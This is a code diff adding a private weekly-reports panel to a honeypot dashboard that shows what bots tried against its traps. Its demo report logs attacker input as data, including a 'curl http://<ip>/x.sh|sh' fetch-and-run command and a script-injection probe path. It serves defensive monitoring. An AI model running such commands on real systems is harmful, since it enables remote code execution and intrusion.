@@ -293,6 +293,14 @@ button.tchip:hover,button.tchip:focus-visible{background:#1c1728}
   </div>
 </section>
 
+<section class="wrap" id="repBox" hidden style="padding-bottom:16px">
+  <div class="box">
+    <div class="sub"><h2>Weekly <em>reports</em></h2><span class="small">What each trap caught, where bots gave up, what they looked for and found nothing. Private: never on the public page.</span></div>
+    <div class="tabs" id="repTabs"><span class="tabs" id="repList"></span><button type="button" id="repNow" aria-pressed="false">This week so far</button><button type="button" class="dl" id="repDl">Download .md</button></div>
+    <pre class="dterm" id="repView" style="max-height:480px;margin-top:12px" tabindex="0" aria-label="Weekly report"></pre>
+  </div>
+</section>
+
 <style>
 .tabs{display:flex;gap:8px;flex-wrap:wrap}
 .tabs button,.dl{margin:0;min-height:40px;padding:6px 14px;font-size:14px;background:#0b0912;color:var(--ink);border:1px solid var(--line);clip-path:none}
@@ -829,6 +837,69 @@ const famSVG=f=>{
      `<text x="${cx}" y="${cy+4}" text-anchor="middle" font-family="Chakra Petch,sans-serif" font-weight="700" font-size="12" fill="#07060b">${esc(initials(f.name))}</text></svg>`;
   return s;
 };
+/* ---------- weekly reports ---------- */
+const DEMO_REPORT=`# ATLAS//ICE weekly report — 2026-W50
+
+demo · dev · 2026-12-07 – 2026-12-14
+
+## Summary
+
+| Metric | This week | Previous | Change |
+|---|---:|---:|---:|
+| Connections | 1840 | 1610 | +14% |
+| Unique IPs | 612 | 590 | +4% |
+| Time wasted | 31h 12m | 27h 40m | +13% |
+| Bans | 214 | 198 | +8% |
+
+## Decoys
+
+| Decoy | Hits | IPs | Depth | Bans | Time held | Change |
+|---|---:|---:|---:|---:|---:|---:|
+| tarpit | 1840 | 540 | 3.4 | 0 | 31h 12m | +14% |
+| wp | 960 | 88 | 10.9 | 41 | 0s | +6% |
+
+Silent this week: vector
+
+## AI shell
+
+| Command | Sessions |
+|---|---:|
+| cat /proc/cpuinfo | 31 |
+| curl http://<ip>/x.sh\\|sh | 12 |
+
+## Looked for, not found
+
+| Path | Requests |
+|---|---:|
+| /.git/HEAD **new** | 77 |
+| /<script>alert(1)<\/script> | 3 |
+
+## New this week
+
+- path: /.git/HEAD (77)
+`;
+let REPS=[],repCur=null;
+const repShow=(id,text)=>{repCur={id,text};$('repView').textContent=text;
+  for(const b of $('repTabs').querySelectorAll('button[data-id],#repNow'))b.setAttribute('aria-pressed',String((b.dataset.id||'now')===id))};
+const repFetch=async(id,url,opt)=>{
+  if(!LIVE){repShow(id,DEMO_REPORT);return}
+  try{const r=await fetch(url,{cache:'no-store',...opt});repShow(id,r.ok?await r.text():'Could not load this report.')}catch{repShow(id,'Could not load this report.')}
+};
+const drawReports=async()=>{
+  if(PUBLIC){$('repBox').hidden=true;return}
+  $('repBox').hidden=false;
+  REPS=[{id:'2026-W50'}];
+  if(LIVE){try{const r=await fetch('api/weekly',{cache:'no-store'});REPS=r.ok?await r.json():[]}catch{REPS=[]}}
+  const list=$('repList');list.textContent='';
+  for(const x of REPS){const b=document.createElement('button');b.type='button';b.dataset.id=x.id;b.textContent=x.id;b.setAttribute('aria-pressed','false');
+    b.onclick=()=>repFetch(x.id,'api/weekly/'+encodeURIComponent(x.id)+'.md');list.append(b)}
+  if(REPS.length)repFetch(REPS[0].id,'api/weekly/'+encodeURIComponent(REPS[0].id)+'.md');
+  else{repCur=null;$('repView').textContent='No report yet: the first one is written on Monday. Press "This week so far" to see the week in progress.'}
+};
+$('repNow').onclick=()=>repFetch('now','api/weekly/now',{method:'POST'});
+$('repDl').onclick=()=>{if(!repCur)return;const a=document.createElement('a');
+  a.href=URL.createObjectURL(new Blob([repCur.text],{type:'text/markdown'}));a.download=`atlas-ice-${repCur.id==='now'?'this-week':repCur.id}.md`;
+  document.body.append(a);a.click();a.remove();setTimeout(()=>URL.revokeObjectURL(a.href),1000)};
 const drawFamilies=()=>{
   if(!FAM)return;$('famBox').hidden=false;
   $('fams').innerHTML=FAM.length?FAM.map(f=>`<article class="fam">
@@ -1008,7 +1079,7 @@ const demo=()=>{
     {id:'c3',name:'Silent Wraith',size:3,countries:2,first:ag(60*24*2),last:ag(16),
       traits:[{kind:'script',label:'same opening script',value:'uname -a # check kernel ⏎ curl -s http://URL/api/agent-checkin ⏎ GET /api/agent-task/0',n:3}],
       members:[M('5.75.x.x','Feral AI Operator #021','AI Operator','legendary','DE','Germany'),M('34.141.x.x','Chrome Rogue Agent #604','Rogue Agent','legendary','US','USA'),M('35.204.x.x','Feral AI Operator #388','AI Operator','legendary','NL','Netherlands')]}];
-  drawDecoys();drawFamilies();
+  drawDecoys();drawFamilies();drawReports();
   drawBestiary();drawWall();drawBosses();
 
   setTimeout(()=>toast({kind:'achievement',title:'Hourglass',text:'A bot stayed in the tarpit for 6 h 14 min',xp:150}),2500);
@@ -1039,7 +1110,7 @@ const live=st=>{
   PUBLIC=!!st.public;
   if(PUBLIC){for(const id of ['unlockRow','demoBox'])$(id).hidden=true;$('credit').hidden=false;$('term').closest('.box').hidden=true;
     $('note').textContent='A real server, live. Every attack shown here hit a trap.'}
-  B=st.bestiary||null;WALLS=st.walls||null;BOSSES=st.bosses||[];DEC=st.decoys||null;FAM=st.families||null;LIVE=true;drawBestiary();drawWall();drawBosses();drawDecoys();drawFamilies();
+  B=st.bestiary||null;WALLS=st.walls||null;BOSSES=st.bosses||[];DEC=st.decoys||null;FAM=st.families||null;LIVE=true;drawBestiary();drawWall();drawBosses();drawDecoys();drawFamilies();drawReports();
   setReplay(S.replay,S.replayIp);if(!S.replay||!S.replay.length)play();
   const es=new EventSource('api/events');
   es.addEventListener('ev',m=>{const d=JSON.parse(m.data);Object.assign(S,{now:d.now,seconds:d.seconds,bans:d.bans,ai:d.ai,community:d.community});onEvent(d.ev,true)});
